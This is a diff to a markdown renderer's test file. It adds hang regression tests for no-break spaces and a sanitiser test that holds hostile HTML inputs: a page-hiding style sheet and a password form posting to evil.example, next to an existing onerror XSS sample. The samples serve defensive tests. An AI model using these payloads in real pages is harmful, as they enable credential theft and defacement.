@@ -26,6 +26,20 @@ describe('line breaks', () => {
   });
 });
 
+describe('text that made the parser loop for ever', () => {
+  // marked 18.0.0, on an indented line holding a no-break space — what a paste
+  // from a web page or a phone's keyboard leaves. The page froze, and froze
+  // again at every start, on the card it reopened (2026-12-28).
+  const NBSP = String.fromCharCode(0xa0);
+  it.each([
+    'Before\n\n    ' + NBSP + '\n\nAfter',
+    '\t' + NBSP + '\nAfter',
+    '- item\n\n    ' + NBSP + '\n\nAfter',
+  ])('ends: %j', async (src) => {
+    expect(await renderMarkdown(src, { breaks: true })).toContain('After');
+  });
+});
+
 describe('spoiler markdown extension (||…||)', () => {
   it('renders ||text|| as a hidden spoiler span', async () => {
     const html = await parse('La capitale est ||Lisbonne||.');
@@ -103,6 +117,14 @@ describe('renderMarkdown sanitises embedded HTML', () => {
     const html = await parse('<IMG SRC=x OnErRoR = "steal()">');
     expect(html.toLowerCase()).not.toContain('onerror');
     expect(html).not.toContain('steal');
+  });
+
+  // <style> would restyle the whole app, <form> send what is typed in it.
+  it('drops style sheets and forms, not a note\'s own colour', async () => {
+    const html = await parse('<style>*{display:none}</style><form action="https://evil.example/">mot de passe</form>\n\n<span style="color:red">rouge</span>');
+    expect(html).not.toContain('<style');
+    expect(html).not.toContain('<form');
+    expect(html).toContain('<span style="color:red">rouge</span>');
   });
 
   it('keeps the formatting real notes rely on', async () => {
